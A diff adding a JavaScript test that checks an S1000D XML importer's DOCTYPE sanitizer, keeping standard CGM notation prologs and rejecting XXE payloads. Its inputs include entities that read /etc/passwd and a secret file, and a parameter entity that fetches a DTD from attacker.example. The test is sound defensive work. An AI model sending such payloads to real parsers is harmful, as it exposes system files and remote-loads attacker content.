@@ -342,3 +342,109 @@ test('XML file importer inspects S1000D XML, enforces XXE protection, handles du
   assert.equal(builtBroken.action, 'create');
   assert.equal(builtBroken.record?.validationStatus, 'FAIL');
 });
+
+test('S1000D DOCTYPE sanitizer safely strips standard dmodule DTD/NOTATION/NDATA prologs while blocking XXE payloads', () => {
+  const project = createSeedProject();
+  const seedDms = createSeedDataModules(project);
+
+  // 1. Standard S1000D XML with <!DOCTYPE dmodule [ <!NOTATION ...> <!ENTITY ICN-... NDATA cgm> ]>
+  const s1000dWithIcnDoctype = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    `<!DOCTYPE dmodule [
+  <!-- Standard CSDB ICN graphic notation and unparsed entities -->
+  <!NOTATION cgm PUBLIC "-//USA-DOD//NOTATION Computer Graphics Metafile//EN">
+  <!ENTITY ICN-AEROX7-A-292100-A-CAGE1-00001-A-001-01 SYSTEM "ICN-AEROX7-A-292100-A-CAGE1-00001-A-001-01.cgm" NDATA cgm>
+]>
+<dmodule `
+  );
+  const icnCand = inspectXmlImportCandidate({
+    filename: 'csdb-with-doctype.xml',
+    xmlContent: s1000dWithIcnDoctype,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(icnCand.status, 'ready');
+  assert.equal(icnCand.doctypeStripped, true);
+  assert.equal(icnCand.xmlContent.includes('<!DOCTYPE'), false);
+  assert.ok(icnCand.xmlContent.startsWith('<?xml version="1.0"'));
+  assert.equal(icnCand.dmCode, 'DMC-AEROX7-A-29-21-00-00A-720A-A');
+  assert.ok(icnCand.blockCount >= 5);
+
+  // 2. Standard S1000D XML with external SYSTEM DTD reference only
+  const s1000dWithSystemDtd = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    '<!DOCTYPE dmodule SYSTEM "http://www.s1000d.org/S1000D_4-2/xml_schema_flat/proced.dtd">\n<dmodule '
+  );
+  const sysCand = inspectXmlImportCandidate({
+    filename: 'system-dtd.xml',
+    xmlContent: s1000dWithSystemDtd,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(sysCand.status, 'ready');
+  assert.equal(sysCand.doctypeStripped, true);
+  assert.equal(sysCand.xmlContent.includes('<!DOCTYPE'), false);
+
+  // 3. Adversarial XXE: external parsed entity inside <!DOCTYPE dmodule>
+  const xxeParsedEntity = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    '<!DOCTYPE dmodule [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>\n<dmodule '
+  );
+  const xxeParsedCand = inspectXmlImportCandidate({
+    filename: 'xxe-dmodule.xml',
+    xmlContent: xxeParsedEntity,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(xxeParsedCand.status, 'error');
+  assert.ok(xxeParsedCand.errorMessage?.includes('XXE'));
+
+  // 4. Adversarial XXE: quoted "NDATA" inside SYSTEM URI without real NDATA keyword
+  const xxeFakeNdata = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    '<!DOCTYPE dmodule [<!ENTITY xxe SYSTEM "file:///tmp/NDATA/secret.txt">]>\n<dmodule '
+  );
+  const xxeFakeNdataCand = inspectXmlImportCandidate({
+    filename: 'xxe-fake-ndata.xml',
+    xmlContent: xxeFakeNdata,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(xxeFakeNdataCand.status, 'error');
+  assert.ok(xxeFakeNdataCand.errorMessage?.includes('XXE'));
+
+  // 5. Adversarial XXE: parameter entity <!ENTITY % ...> inside <!DOCTYPE dmodule>
+  const xxeParamEntity = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    '<!DOCTYPE dmodule [<!ENTITY % pe SYSTEM "http://attacker.example/dtd">]>\n<dmodule '
+  );
+  const xxeParamCand = inspectXmlImportCandidate({
+    filename: 'xxe-param.xml',
+    xmlContent: xxeParamEntity,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(xxeParamCand.status, 'error');
+  assert.ok(xxeParamCand.errorMessage?.includes('XXE'));
+
+  // 6. Non-S1000D custom DOCTYPE root
+  const customDoctype = SAMPLE_IMPORTABLE_S1000D_XML.replace(
+    '<dmodule ',
+    '<!DOCTYPE customRoot SYSTEM "evil.dtd">\n<dmodule '
+  );
+  const customCand = inspectXmlImportCandidate({
+    filename: 'custom-doctype.xml',
+    xmlContent: customDoctype,
+    resources: DEFAULT_EMPTY_RESOURCES,
+    existingModules: seedDms,
+    projectId: project.id,
+  });
+  assert.equal(customCand.status, 'error');
+  assert.ok(customCand.errorMessage?.includes('XXE'));
+});
+
